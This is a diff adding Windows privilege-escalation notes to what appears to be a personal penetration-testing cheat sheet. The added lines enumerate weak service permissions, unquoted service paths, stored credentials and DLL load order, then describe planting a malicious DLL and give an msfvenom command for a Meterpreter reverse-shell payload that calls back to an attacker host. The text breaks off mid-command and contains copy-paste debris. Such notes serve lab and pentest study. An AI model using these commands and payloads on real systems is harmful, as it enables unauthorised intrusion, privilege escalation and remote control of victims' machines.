@@ -89,6 +89,30 @@ sudo ip link set wlan0 up
 
 
 
+## windows exploitation 
+
+reg query HKCU\Software\Policies\Microsoft\Windows\Installer
+reg query HKLM\Software\Policies\Microsoft\Windows\Installer
+
+icacls "C:\Path\To\Service.exe"
+
+wmic service get name,displayname,pathname,startmode | findstr /i "Auto" | findstr /i /v "C:\Windows\\"
+
+cmdkey /list
+
+schtasks /query /fo LIST /v
+
+# List all service registry keys
+reg query "HKLM\SYSTEM\CurrentControlSet\Services" > services.txt
+
+# Replace YourServiceName with one of the service names found above
+icacls "HKLM\SYSTEM\CurrentControlSet\Services\YourServiceName"
+
+If Users, Authenticated Users, or a low-privileged group has (F) or (W) permissions on any key = vulnerable.
+
+
+
+
 | **Purpose**               | **Command**                                 |
 | ------------------------- | ------------------------------------------- |
 | List users                | `net user`                                  |
@@ -130,3 +154,59 @@ runas /user:Administrator cmd
 # Find files with sensitive info
 dir /s *pass*  # (Look for creds)
 
+
+
+
+1. Check service executable path (to find unquoted or suspicious paths)
+powershell
+Copy
+Edit
+Get-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\<ServiceName>" -Name ImagePath
+Example (replace <ServiceName> with actual service):
+
+Get-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\wuauserv" -Name ImagePath
+
+2. List services and their executable paths
+
+Get-WmiObject win32_service | Select-Object Name, PathName, StartMode, State | Format-Table -AutoSize
+
+3. Check for unquoted service paths (common DLL hijacking vector)
+Run this PowerShell snippet to list services with unquoted paths containing spaces:
+
+
+Get-WmiObject win32_service | 
+Where-Object { $_.PathName -match ' ' -and $_.PathName -notmatch '^"(.+)"' } | 
+Select-Object Name, PathName
+
+4. Check directory permissions (where DLLs are loaded)
+Use icacls to view permissions of directories where DLLs might be placed:
+
+icacls "C:\Path\To\Directory"
+Example:
+
+icacls "C:\Program Files\SomeApp"
+
+5. Monitor DLL loading (using Sysinternals ProcMon)
+Download and run Process Monitor: https://docs.microsoft.com/en-us/sysinternals/downloads/procmon
+
+Filter by process name or path.
+
+Watch the DLLs being loaded and their search order.
+
+Look for NAME NOT FOUND or suspicious DLL load attempts.
+
+6. List loaded modules (DLLs) of a running process
+Using PowerShell:
+
+Get-Process -Name <process_name> | Select-Object -ExpandProperty Modules | Select-Object ModuleName, FileName
+
+Get-Process -Name notepad | Select-Object -ExpandProperty Modules | Select-Object ModuleName, FileName
+
+7. Create and place malicious DLL
+Use tools like msfvenom (from Metasploit) to generate malicious DLL payloads.
+
+Copy the malicious DLL to a writable directory searched by the vulnerable service/app.
+
+Example generating DLL payload (Meterpreter reverse shell):
+
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<your-ip> LPORT=<your-port> -f dl
